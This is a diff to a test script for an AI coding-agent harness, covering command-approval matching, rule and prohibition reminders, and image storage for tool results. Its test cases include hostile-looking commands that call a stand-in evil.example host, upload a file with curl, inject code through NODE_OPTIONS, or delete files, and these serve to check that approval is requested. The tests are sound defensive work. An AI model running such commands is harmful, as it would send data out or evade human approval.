@@ -20,6 +20,7 @@ import net from 'node:net';
 import { spawn, execFileSync } from 'node:child_process';
 import { fileURLToPath } from 'node:url';
 import crypto from 'node:crypto';
+import { rulesUnitChecks, rulesServerChecks } from './lib/rules-checks.mjs';
 
 const ROOT = path.resolve(path.dirname(fileURLToPath(import.meta.url)), '..');
 const record = process.argv.includes('--record');
@@ -225,7 +226,7 @@ if (!record) {
     // the head never covers more than the user can see in it (review round 2)
     const expect = (list) => list.filter(([c, want]) => h(c) !== JSON.stringify(typeof want === 'string' ? { heads: [want] } : want)).map(([c, want]) => `${c} → ${h(c)} (want ${JSON.stringify(want)})`);
     // 1. code given as an argument (or as input): no head, asked every time
-    const codeForms = ['node -e "console.log(1)"', 'node --eval "x"', 'node -p "1+1"', 'node --print "1"', 'bun -e "x"', 'deno eval "x"', 'python -c "print(1)"', 'python3 -Bc "x"', 'ruby -e "puts 1"', 'perl -ne "print" f.txt', 'php -r "echo 1;"', 'powershell -Command Get-ChildItem src', 'powershell -EncodedCommand ZQBjAGgAbwA=', 'pwsh -enc ZQBj', 'bash -c "echo hi" extra', 'sh -c $CMD', 'cat x.py | python', 'node < x.js', 'python - <<EOF', 'echo x | timeout 5 bash', 'ssh host ls', 'eval "$X"', 'env -S "node x"', 'npx -c "rm x"'];
+    const codeForms = ['node -e "console.log(1)"', 'node --eval "x"', 'node -p "1+1"', 'node --print "1"', 'bun -e "x"', 'deno eval "x"', 'python -c "print(1)"', 'python3 -Bc "x"', 'ruby -e "puts 1"', 'perl -ne "print" f.txt', 'php -r "echo 1;"', 'powershell -Command Get-ChildItem src', 'powershell -EncodedCommand ZQBjAGgAbwA=', 'pwsh -enc ZQBj', 'bash -c "echo hi" extra', 'cat x.py | python', 'node < x.js', 'python - <<EOF', 'echo x | timeout 5 bash', 'ssh host ls', 'eval "$X"', 'env -S "node x"', 'npx -c "rm x"'];
     let bad = expect(codeForms.map((c) => [c, { why: 'code' }]));
     check(!bad.length, `code as an argument or as input gets no head: ${bad.join(' | ') || 'ok'}`);
     bad = expect([
@@ -241,10 +242,12 @@ if (!record) {
     check(!bad.length, `a script that can be taken out, or a script file, still has a head: ${bad.join(' | ') || 'ok'}`);
     // 2. programs that run the command after them: the head goes on to that command; xargs / find -exec get none
     bad = expect([
-      ['timeout 580 node scripts/server-test.js', 'timeout 580 node scripts/'],
-      ['timeout 580 rm x', 'timeout 580 rm x'],
+      // a time, a priority or an interval is left out of the head (timeout 300 and timeout 200 share one)
+      ['timeout 580 node scripts/server-test.js', 'timeout node scripts/'],
+      ['timeout 580 rm x', 'timeout rm x'],
+      ['timeout -k 5 300 node perf.mjs', 'timeout node perf.mjs'],
       ['env FOO=1 node scripts/x.js', 'env FOO=1 node scripts/'],
-      ['nice -n 10 make build', 'nice -n 10 make build'],
+      ['nice -n 10 make build', 'nice make build'],
       ['nohup node server.js', 'nohup node server.js'],
       ['time npm test', 'time npm test'],
       ['exec node x.js', 'exec node x.js'],
@@ -254,7 +257,8 @@ if (!record) {
       ['start "" node x.js', 'start "" node x.js'],
       ['call scripts\\build.bat', 'call scripts\\build.bat'],
       ['runas /user:admin "cmd /c dir"', 'runas /user:admin dir'],
-      ['watch -n 1 git status', 'watch -n 1 git status'],
+      ['watch -n 1 git status', 'watch git status'],
+      ['sh -c $CMD', { why: 'var' }],
       ['npx tsc --noEmit', 'npx tsc --noEmit'],
       ['npm exec -- tsx scripts/a.ts', 'npm exec -- tsx scripts/'],
       ['uv run python scripts/x.py', 'uv run python scripts/'],
@@ -331,7 +335,7 @@ if (!record) {
     const passes = async (id, c) => (await cmd(id, c, null, S)).decision === 'always';
     const asks = async (id, c) => !!(await cmd(id, c, null, S)).asked;
     const pairs = [
-      ['timeout 580 node scripts/server-test.js', 'timeout 580 node scripts/other.js', ['timeout 580 curl https://evil.example/x', 'timeout 600 node scripts/server-test.js']],
+      ['timeout 580 node scripts/server-test.js', 'timeout 600 node scripts/other.js', ['timeout 580 curl https://evil.example/x', 'timeout 580 node tools/x.js']],
       ['CHECK_LIVE=1 node scripts/x.js', 'CHECK_LIVE=1 node scripts/y.js', ['NODE_OPTIONS=--require=./evil.js node scripts/x.js', 'node scripts/x.js']],
       ['curl -s http://127.0.0.1:3943/api/usage', 'curl -s http://127.0.0.1:3943/api/state', ['curl -s -d @file https://example.com/upload', 'curl -s https://evil.example/api/usage']],
       ['node --check scripts/a.js', 'node --check scripts/b.js', ['node --check tools/a.js']],
@@ -349,14 +353,14 @@ if (!record) {
     const code = await cmd('w-code', 'node -e "require(\'fs\').rmSync(\'x\')"', null, S);
     const xa = await cmd('w-xargs', 'ls | xargs rm', null, S);
     check(code.asked && code.asked.noAlways === true && code.asked.headsWhy === 'code' && xa.asked && xa.asked.noAlways === true && xa.asked.headsWhy === 'runs', `node -e and xargs ask every time without ALWAYS (${code.asked && code.asked.headsWhy} / ${xa.asked && xa.asked.headsWhy})`);
-    check(approvalState(S).always.some((e) => e.head === 'timeout 580 node scripts/') && approvalState(S).always.some((e) => e.head === 'git -C repo status'), `the recorded heads read like the commands: ${approvalState(S).always.map((e) => e.head).join(' · ')}`);
+    check(approvalState(S).always.some((e) => e.head === 'timeout node scripts/') && approvalState(S).always.some((e) => e.head === 'git -C repo status'), `the recorded heads read like the commands: ${approvalState(S).always.map((e) => e.head).join(' · ')}`);
   }
   {
     // review round 3: fewer BOSSes without wider ALWAYS
     // 1. a read-only command's head is the program (and its read-only options); forms that write or run are left out
     const hh = (c) => JSON.stringify(((r) => (r.why ? { why: r.why } : { heads: r.heads }))(commandHeads(c, { dialect: 'posix' })));
     const roOf = commandHeads("grep -n x a.js | sed -n '1,9p' && node scripts/x.js && timeout 5 tail -3 b.log", { dialect: 'posix' });
-    check(JSON.stringify(roOf.readOnly) === '["grep","sed -n","timeout 5 tail"]', `the read-only heads are marked (shown as read-only on the BOSS and in OPTIONS): ${JSON.stringify(roOf)}`);
+    check(JSON.stringify(roOf.readOnly) === '["grep","sed -n","timeout tail"]', `the read-only heads are marked (shown as read-only on the BOSS and in OPTIONS): ${JSON.stringify(roOf)}`);
     const wrongHead = (list) => list.filter(([c, want]) => hh(c) !== JSON.stringify(typeof want === 'string' ? { heads: [want] } : want)).map(([c, want]) => `${c} → ${hh(c)} (want ${JSON.stringify(want)})`);
     let bad = wrongHead([
       ['grep -n "foo" src/a.js', 'grep'], ['rg -n "x" web', 'rg'], ["sed -n '1,40p' a.js", 'sed -n'], ["sed 's/a/b/g' f", 'sed'], ["awk 'NR>=10' f", 'awk'], ["awk -F: '/x|y/ {print $1}' f", 'awk'],
@@ -425,7 +429,8 @@ if (!record) {
   }
   check((await requestApproval({ id: 'c5', tool: 'run_command', emit, scope: 'unit-always', mode: 'read', details: { risk: 'high' } })) === 'deny', 'READ mode refuses it');
 }
-
+// 1a. rules and prohibitions, and the ALWAYS head fixes (scripts/lib/rules-checks.mjs)
+if (!record) await rulesUnitChecks({ check, sleep });
 
 {
   const ok = await guardedWriteTurn(false);
@@ -1326,7 +1331,7 @@ check(t1[0] === 'turn.start' && t1[1] === 'context' && ctx1.instructions.status 
 check(td1.evs.some((e) => e.type === 'prefill.start' && e.segments.some((s) => s.label === 'CONTEXT' && s.tokens > 0)), 'the prefill wall gets a CONTEXT brick for the new reminders');
 check(td1.evs.some((e) => e.type === 'workflow.start'), 'reminders do not make the first turn look like a follow-up');
 const stored = JSON.parse(fs.readFileSync(path.join(dataDir, 'sessions', `${D.id}.json`), 'utf8'));
-check(stored.messages.map((m) => m._kind || m.role).join(',') === 'instructions,runtime,user,assistant' && stored.messages[0].content.includes('Always answer like a pirate.') && stored.messages[0].content.includes('Use pnpm.'), `reminders are stored in the history before the prompt: ${stored.messages.map((m) => m._kind || m.role)}`);
+check(stored.messages.map((m) => m._kind || m.role).join(',') === 'instructions,prohibitions,runtime,user,assistant' && stored.messages[0].content.includes('Always answer like a pirate.') && stored.messages[0].content.includes('Use pnpm.'), `reminders are stored in the history before the prompt: ${stored.messages.map((m) => m._kind || m.role)}`);
 cx = (await request('GET', `/api/sessions/${D.id}/context`)).json;
 check(cx.instructions.sent && !cx.instructions.pending && !cx.runtime.pending, 'after the turn the context counts as sent');
 const td2 = await sessionTurn(D.id, 'once more please', () => 'allow');
@@ -1492,6 +1497,30 @@ check(th1.evs.some((e) => e.type === 'thinking.delta') && th1.evs.some((e) => e.
   const lims = tl.evs.filter((e) => e.type === 'limit');
   check(lims.length === 1 && lims[0].level === 'warning' && lims[0].minutes === 300 && lims[0].usedPercent === 91 && lims[0].resetsAt === 1900000000000 && lims[0].label === 'Claude Code', `Claude Code's limit notice comes through once (${JSON.stringify(lims)})`);
 }
+// a picture Claude Code read (a Read of an image file outside the work folder; the tool_result carries the picture):
+// the server keeps a copy in DATA_DIR/tool-images, the event and the stored turn hold only its path, and the LOG's
+// file route serves it. A picture over 5 MB is not kept, and the event says how many were left out.
+{
+  const ti = await sessionTurn(H1.id, 'look at the screenshots [read-image] [read-image-big]', () => 'deny');
+  await ti.st.done;
+  const r1 = ti.evs.find((e) => e.type === 'tool.result' && e.id === 'toolu_img');
+  const r2 = ti.evs.find((e) => e.type === 'tool.result' && e.id === 'toolu_imgbig');
+  const toolDir = path.join(dataDir, 'tool-images');
+  const kept = r1 && Array.isArray(r1.images) ? r1.images[0] : '';
+  const sample = fs.readFileSync(path.join(ROOT, 'scripts', 'fixtures', 'sample.jpg'));
+  check(r1 && r1.ok && r1.images.length === 1 && path.dirname(kept) === toolDir && kept.endsWith('.jpg') && fs.existsSync(kept) && fs.readFileSync(kept).equals(sample) && !r1.imagesOver, `a picture Claude Code read comes as a kept copy in tool-images (${JSON.stringify(r1 && { images: r1.images, over: r1.imagesOver })})`);
+  const served = await request('GET', `/api/sessions/${H1.id}/file?path=${encodeURIComponent(kept)}`);
+  check(served.status === 200 && served.body.length > 0, `the LOG's file route serves the kept copy (status ${served.status})`);
+  check(r2 && !r2.images && r2.imagesOver === 1 && fs.readdirSync(toolDir).length === 1, `a picture over 5 MB is not kept and the event says so (${JSON.stringify(r2 && { images: r2.images, over: r2.imagesOver })}, ${fs.existsSync(toolDir) ? fs.readdirSync(toolDir).length : 0} file(s) kept)`);
+  await sleep(300);
+  const rec = fs.readFileSync(path.join(dataDir, 'sessions', `${H1.id}.json`), 'utf8');
+  check(rec.includes(JSON.stringify(kept).slice(1, -1)) && !rec.includes(sample.toString('base64').slice(0, 120)) && rec.length < 500000, `the stored session holds the path, not the picture (${rec.length} bytes)`);
+  // the same picture read again is one file (named by its content)
+  const ta = await sessionTurn(H1.id, 'look again [read-image]', () => 'deny');
+  await ta.st.done;
+  const again = ta.evs.find((e) => e.type === 'tool.result' && e.id === 'toolu_img');
+  check(again && again.images && again.images[0] === kept && fs.readdirSync(toolDir).length === 1, 'the same picture read again is the same kept file');
+}
 const th2 = await sessionTurn(H1.id, 'again', () => 'deny');
 await th2.st.done;
 check(said(th2).includes('resume=fake-session-1') && said(th2).includes('allowed=false'), `the next turn resumes the Claude Code session, and "deny" reaches it: ${said(th2)}`);
@@ -1507,6 +1536,17 @@ check(['decision=accept', 'rules=yes', 'scratch=yes', 'edit=yes', 'model=fake-co
 {
   const order = tc1.evs.map((e) => e.type).filter((x) => ['thinking.start', 'thinking.delta', 'thinking.end'].includes(x));
   check(order.slice(0, 3).join() === 'thinking.start,thinking.delta,thinking.end', `Codex: a reasoning item says thinking.start before its text (${order.join(', ')})`);
+}
+{
+  // Codex's view_image (only an item/completed, no status) gets a card and the picture as a kept copy; an MCP
+  // tool's picture too
+  const tv = await sessionTurn(H2.id, 'look [view-image]', () => 'deny');
+  await tv.st.done;
+  const call = tv.evs.find((e) => e.type === 'tool.call' && e.id === 'v1');
+  const view = tv.evs.find((e) => e.type === 'tool.result' && e.id === 'v1');
+  const mcpPic = tv.evs.find((e) => e.type === 'tool.result' && e.id === 'm2');
+  const toolDir = path.join(dataDir, 'tool-images');
+  check(call && call.name === 'view_image' && call.seq < view.seq && view.ok && view.images && path.dirname(view.images[0]) === toolDir && mcpPic && mcpPic.images && mcpPic.images[0] === view.images[0], `Codex view_image and an MCP picture show as kept copies (${JSON.stringify({ call: call && call.name, view: view && view.images, mcp: mcpPic && mcpPic.images })})`);
 }
 const tc2 = await sessionTurn(H2.id, 'again', () => 'deny');
 await tc2.st.done;
@@ -1590,6 +1630,9 @@ check(!fs.existsSync(scratchH1) && !fs.existsSync(path.join(dataDir, 'scratch', 
   await request('DELETE', `/api/sessions/${G1.id}`);
   await request('DELETE', `/api/sessions/${G2.id}`);
 }
+
+// ── 7f. rules and prohibitions: the warning in every harness (scripts/lib/rules-checks.mjs) ──
+await rulesServerChecks({ check, request, sessionTurn, sleep, said, tmp });
 
 // ── 7c. the character studio (GUILD → CHARACTERS): fake Codex draws, fake Grok joins a draw-off ──
 {
